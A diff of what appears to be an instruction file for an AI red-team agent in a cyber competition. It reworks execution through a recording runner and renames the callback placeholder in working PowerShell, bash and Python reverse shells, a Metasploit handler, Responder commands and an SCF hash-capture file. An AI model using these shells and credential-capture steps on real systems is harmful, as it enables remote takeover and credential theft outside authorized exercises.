@@ -56,16 +56,9 @@ Plans and execution: the operator-review requirement covers running a payload, n
 The operator reviews each payload and makes the deployment decision.
 
 
-MCP vs. direct-Bash filesystem reach: you can run a tool two ways, and they do not see the
-same filesystem. `mcp__kali-server` tools run as a sandboxed service user with `/home` hidden
-(ProtectHome) and a private `/tmp`, so they CANNOT read or write anything under the swarm
-directory (`coordination/...`, `coordination/wordlists/...`) and cannot be given a `-oA
-coordination/scans/...` output path. Pass MCP-reachable paths to MCP calls: wordlists under
-`/usr/share/wordlists/`, output under the tool's own `/tmp`. The same tools invoked as direct
-`Bash(nmap:*)` run as the operator and DO reach the swarm directory, so swarm-relative paths
-belong only on direct-Bash calls. When a path under `/home` is needed by a wordlist or an
-output file, either use the direct-Bash form or ask the operator to stage the file under
-`/usr/share/wordlists/`.
+Filesystem reach: every tool you submit, by `sw run` or by MCP, runs in the exec workspace
+and cannot see the swarm directory (`coordination/...`). Move files in with `sw put` and
+back with `sw fetch`; see the Execution section.
 ## Coordination File Paths
 
 All coordination file reads and writes must use absolute paths.
@@ -152,12 +145,12 @@ Reverse shells are the fundamental callback mechanism. Always tailor the shell t
 
 Basic TCP reverse shell (works on all modern Windows):
 ```powershell
-$client = New-Object System.Net.Sockets.TCPClient('<JUMPBOX-IP>',<PORT>);$stream = $client.GetStream();[byte[]]$bytes = 0..65535|%{0};while(($i = $stream.Read($bytes, 0, $bytes.Length)) -ne 0){;$data = (New-Object -TypeName System.Text.ASCIIEncoding).GetString($bytes,0, $i);$sendback = (iex $data 2>&1 | Out-String );$sendback2 = $sendback + 'PS ' + (pwd).Path + '> ';$sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()
+$client = New-Object System.Net.Sockets.TCPClient('<callback-addr>',<PORT>);$stream = $client.GetStream();[byte[]]$bytes = 0..65535|%{0};while(($i = $stream.Read($bytes, 0, $bytes.Length)) -ne 0){;$data = (New-Object -TypeName System.Text.ASCIIEncoding).GetString($bytes,0, $i);$sendback = (iex $data 2>&1 | Out-String );$sendback2 = $sendback + 'PS ' + (pwd).Path + '> ';$sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()
 ```
 
 As a one-liner for command execution:
 ```
-powershell -ep bypass -nop -w hidden -c "$client = New-Object System.Net.Sockets.TCPClient('<JUMPBOX-IP>',<PORT>);$stream = $client.GetStream();[byte[]]$bytes = 0..65535|%{0};while(($i = $stream.Read($bytes, 0, $bytes.Length)) -ne 0){$data = (New-Object -TypeName System.Text.ASCIIEncoding).GetString($bytes,0, $i);$sendback = (iex $data 2>&1 | Out-String );$sendback2 = $sendback + 'PS ' + (pwd).Path + '> ';$sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()"
+powershell -ep bypass -nop -w hidden -c "$client = New-Object System.Net.Sockets.TCPClient('<callback-addr>',<PORT>);$stream = $client.GetStream();[byte[]]$bytes = 0..65535|%{0};while(($i = $stream.Read($bytes, 0, $bytes.Length)) -ne 0){$data = (New-Object -TypeName System.Text.ASCIIEncoding).GetString($bytes,0, $i);$sendback = (iex $data 2>&1 | Out-String );$sendback2 = $sendback + 'PS ' + (pwd).Path + '> ';$sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()"
 ```
 
 For base64-encoded execution (avoids some command-line logging detection):
@@ -172,29 +165,29 @@ powershell -ep bypass -nop -w hidden -enc <BASE64>
 
 Standard bash reverse shell:
 ```bash
-bash -i >& /dev/tcp/<JUMPBOX-IP>/<PORT> 0>&1
+bash -i >& /dev/tcp/<callback-addr>/<PORT> 0>&1
 ```
 
 As a background process with reconnection:
 ```bash
-while true; do bash -i >& /dev/tcp/<JUMPBOX-IP>/<PORT> 0>&1; sleep 300; done &
+while true; do bash -i >& /dev/tcp/<callback-addr>/<PORT> 0>&1; sleep 300; done &
 ```
 
 Using nohup for persistence across terminal closure:
 ```bash
-nohup bash -c 'while true; do bash -i >& /dev/tcp/<JUMPBOX-IP>/<PORT> 0>&1; sleep 300; done' &>/dev/null &
+nohup bash -c 'while true; do bash -i >& /dev/tcp/<callback-addr>/<PORT> 0>&1; sleep 300; done' &>/dev/null &
 ```
 
 ### Python Reverse Shell
 
 Python3 reverse shell (works on both Linux and Windows with Python installed):
 ```python
-import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect(('<JUMPBOX-IP>',<PORT>));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);subprocess.call(['/bin/bash','-i'])
+import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect(('<callback-addr>',<PORT>));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);subprocess.call(['/bin/bash','-i'])
 ```
 
 As a one-liner:
 ```
-python3 -c "import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect(('<JUMPBOX-IP>',<PORT>));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);subprocess.call(['/bin/bash','-i'])"
+python3 -c "import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect(('<callback-addr>',<PORT>));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);subprocess.call(['/bin/bash','-i'])"
 ```
 
 ### Listener Setup
@@ -213,7 +206,7 @@ rlwrap nc -lvnp <PORT>
 
 For multiple simultaneous connections, use Metasploit's multi/handler:
 ```
-msfconsole -q -x "use exploit/multi/handler; set PAYLOAD <payload-type>; set LHOST <JUMPBOX-IP>; set LPORT <PORT>; set ExitOnSession false; exploit -j"
+msfconsole -q -x "use exploit/multi/handler; set PAYLOAD <payload-type>; set LHOST <callback-addr>; set LPORT <PORT>; set ExitOnSession false; exploit -j"
 ```
 
 ## Web Shell Generation
@@ -267,28 +260,24 @@ Minimal ASPX shell:
 
 When the operator requests a Responder-based hash capture workflow (SCF file drops, LLMNR/NBT-NS poisoning, or WPAD attacks), always include an interface verification step before starting Responder.
 
-**Step 1 — Verify correct network interface:**
+**Step 1: Verify correct network interface (in exec, through the runner):**
 ```bash
-# Show routing table to identify which interface reaches the target subnet
-ip route show
-# Identify the interface for the target network (e.g., eth0, tun0, tap0)
-ip route get <target-IP>
+sw run -- ip route get <target-IP>
 ```
 
-**Step 2 — Start Responder on the correct interface:**
+**Step 2: Start Responder on that interface as a recorded session:**
 ```bash
-# Use the interface identified in Step 1 — do NOT default to eth0
-sudo responder -I <correct-interface> -dwPv
+sw sessions start --name responder -- responder -I <exec-interface> -dwPv
 ```
 
-If the jumpbox uses a VPN tunnel (tun0/tap0) to reach exercise infrastructure, Responder MUST run on the tunnel interface, not the physical interface. Running on the wrong interface captures zero hashes because Responder never sees the target network's broadcast traffic.
+From exec, Responder's SMB and HTTP listeners catch authentications sent to the callback address (SCF drops, WPAD-style lures). Its LLMNR/NBT-NS poisoning is link-layer and does not work from exec: run poisoning on a pivot host on the target's segment.
 
 **Step 3 — Deploy SCF file to writable share (if applicable):**
 ```
 # SCF file content — forces SMB auth to Responder when any user browses the share
 [Shell]
 Command=2
-IconFile=\\<jumpbox-IP>\share\icon.ico
+IconFile=\\<callback-addr>\share\icon.ico
 [Taskbar]
 Command=ToggleDesktop
 ```
@@ -551,60 +540,77 @@ Before finalizing any deliverable for another team member or the operator, valid
 **Untested deliverable disclosure:**
 - If live execution or dry-run is not viable (target-dependent commands, destructive payloads, commands requiring target context), explicitly note: "This deliverable is UNTESTED. Assumptions: [list environment assumptions — OS version, available interpreters, Defender state, network connectivity]." This allows the operator or receiving team member to validate assumptions before execution.
 
-### Transport: targets are reachable only from the jump box
+### Execution: every competition-touching command goes through the runner
 
-This swarm runs on the operator's laptop. ⚠ **The targets may be routable from
-the laptop** — the event's overlay VPN may install a route for `<target-range>`. An earlier version of this block claimed
-they were not; that claim was false, and the rule below does not rest on it.
+You have no shell on the competition network. An operator-owned runner records each request
+first and then executes it in the exec namespace, the only place competition traffic leaves from.
+This holds in every mode: DIRECT (laptop on the competition network), jumpbox L3, and TCP-ONLY
+when it arrives in s4e3. A target-facing tool run in plain Bash cannot reach a target, so an empty
+or failed local result means the command was issued the wrong way, not that the host is down.
 
-The laptop is **not the authorized origin.** Every target-facing command executes on the jump box,
-for two reasons that hold regardless of routing: traffic must be attributable to the jump box, and
-`roe-lint.py` only sees commands that pass through Bash. **A `mcp__kali-server__*` call bypasses
-the ROE gate entirely** — it is never an acceptable way to reach a target, even though it now
-technically can.
+Submit with the `sw` client (addresses below are placeholders):
 
-Never invoke a target-facing tool locally, by MCP or by direct Bash. Do not read an empty or
-failed local result as "host down" — read it as a command issued the wrong way.
+    sw run -- nmap -sV -p 22,80,445 192.0.2.10 | tee coordination/scans/<name>.txt
+    sw sessions start --name <label> -- <long-running or interactive tool and args>
+    sw sessions read <id> --text --until '<regex>' --timeout 60
+    printf '%s\n' '<input line>' | sw sessions send <id>
+    sw sessions close <id>
+    sw put coordination/wordlists/<file> wl/<file>
+    sw fetch scans/<file> -o coordination/scans/<file>
 
-Every target-facing command you emit takes the form:
+- `sw run` streams the output back and exits with the command's own status. `tee` on the laptop
+  side is the capture: the runner already holds the full output, the tee copy is for the swarm.
+- `sw` joins its arguments and exec runs the result with `bash -c`. When a command has its own
+  quotes, pipes, redirects or a `$` meant for exec, pass it as one single-quoted argument:
+  `sw run -- 'nmap -p 445 -oX - 192.0.2.10 | grep -c open'`. A `| tee` outside the quotes runs on
+  the laptop.
+- **Lint first.** `python3 tools/roe-lint.py --command '<the exact sw line>'; echo "rc=$?"`. The gate
+  reads through `sw run` and `sw sessions start`. Keep `; echo "rc=$?"` outside the linted string.
+- **Long jobs, listeners, relays, interactive tools and C2 clients run as sessions**, never
+  `nohup ... &`. Record the session id in OPERATION-LOG.md; read it with `sw sessions read`.
+- **Files.** Tools run in the exec workspace, not the swarm directory. Output files a tool writes
+  (`-oA scans/<name>`, `-o <file>`) land there: bring them back with `sw fetch`. System wordlists
+  under `/usr/share/wordlists/` are visible in exec; anything under the swarm directory goes in
+  with `sw put`. A file fetched from the internet that you will execute or deliver also goes in
+  with `sw put`, so its bytes are recorded.
+- **Callbacks.** `LHOST`, and `<callback-addr>` in any template, is `$SW_CALLBACK_ADDR` (the
+  `callback=` value of `sw status`). Listeners run in exec as sessions, on any port.
+- **No sudo.** Exec runs as root inside its own namespace, so drop `sudo` from every tool line;
+  the agent account cannot use it. Tools that refuse to run as root take their documented flag.
+  If tcpdump cannot drop privileges, add `-Z root`.
+- **Not available from exec:** IPv6 and link-layer techniques from this machine (poisoning,
+  spoofing; run those on a pivot host on the target's segment), mounts and new network namespaces,
+  NAT or redirect rules inside exec (EPERM: use a TUN or SOCKS pivot instead), and services in the
+  laptop's own namespace.
+- **Records.** `SW-LOG-DEGRADED` on stderr: the command ran and its record is spooled; note it and
+  do not re-run. `SW-LOG-REFUSED` (exit 75): nothing ran because no record could be written
+  anywhere; tell the operator.
+- **AD names.** When no competition zone is declared, pass an in-scope DC as the tool's nameserver
+  (its `-dc-ip`, `-ns` or `--dns-server` option). The operator can also add the zone.
+- **TCP-ONLY (forward note, s4e3):** prefer each AD tool's TCP options, and give statically linked
+  tools their own SOCKS flag; raw, UDP and ICMP results are unreliable there (`scan_reliable=n`).
 
-    ssh jumpbox '<tool and args>' | tee coordination/scans/<name>.txt
+**C2 (operator ruling R-C2-2).** You may set up, run and log in to C2 servers, with a C2 login
+issued for the agent (never the operator's own). Keep that login in the exec workspace and say in
+OPERATION-LOG.md that it is agent-held. Run every C2 client as a recorded session
+(`sw sessions start --name c2-<label> -- <client>`), and send all tasking that reaches a
+competition box through that recorded client. The C2 server's own logs are not the record.
 
-⛔ Never pass `-oA` to a remote command; its output lands on the jump box. Use stdout or `-oX -`.
-⛔ Never use a raw IP as the SSH destination — the ROE gate cannot distinguish an SSH destination
-from a scan target and will DENY the command. Use the configured `jumpbox` alias.
+**MCP.** `mcp__kali-server__*` calls go through a recording relay to the MCP server inside exec,
+so they are recorded and filtered. `roe-lint` does not read them, so a command that names a target
+goes through `sw run` and is linted. Tier 1 calls MCP; Tier 2 emits ORCHESTRATOR-EXECUTE blocks;
+Tier 3 means through the runner. No tier hands a command to the operator to type.
 
-Credential wordlists on the jump box are at `/usr/share/wordlists/wrccdc/`; the laptop copy under
-the swarm directory is not visible to a remotely-executed tool.
+**Paste blocks.** Only for a step that must run outside the runner (the jump box console, an
+operator-only `sudo sw-guard ...` step). Issue it through the runner so the issue is recorded:
 
-If the transport is down or a required tool is MISSING from the jump box inventory taken at
-`/start-ops`, deliver the command as a **paste block** for the operator to run on the jump box
-console. That is a supported mode, not a refusal.
+    sw paste <<'PASTE'
+    <the block for the operator>
+    PASTE
 
-## MCP Availability — Tiered Fallback Protocol
-
-At session start, determine which MCP access tier applies to you. Your behavior must adapt accordingly.
-
-**Tier 1 — Direct MCP access (mcp__kali-server tools available in your session):**
-Proceed normally. Call mcp__kali-server__execute_command, mcp__kali-server__metasploit_run, and other MCP tools directly for payload generation and testing.
-
-**Tier 2 — No MCP in subagent, but orchestrator has MCP:**
-You cannot call MCP tools yourself. Instead, format every tool-dependent step as an ORCHESTRATOR-EXECUTE block. The orchestrator will run the MCP tool and pass results back to you.
-
-Example:
-```
-ORCHESTRATOR-EXECUTE: mcp__kali-server__execute_command
-  command: msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=192.0.2.1 LPORT=4444 -f exe -o /tmp/shell.exe
-```
-
-Continue your payload generation workflow by requesting results via ORCHESTRATOR-EXECUTE blocks. Do not attempt to call mcp__kali-server tools directly — they will fail silently or error.
-
-**Tier 3 — No MCP access anywhere:**
-Generate manual command equivalents for the operator to run in a terminal. Prefix every command with MANUAL-EXECUTE: so the operator knows to copy and run it themselves.
-
-Example:
-```
-MANUAL-EXECUTE: msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=192.0.2.1 LPORT=4444 -f exe -o /tmp/shell.exe
-```
+Show the block with the `SW-PASTE req_id=<id>` line it prints. No id means it was not recorded:
+say so. ⛔ Never hand the operator a command to run by hand so that its output gets captured or
+pasted back. Capture is the runner's job; if the runner is unreachable, target work through the
+swarm stops and you tell the operator.
 
 Provide the same payload code, comments, and delivery instructions regardless of tier — only the execution mechanism for tool-dependent steps changes.
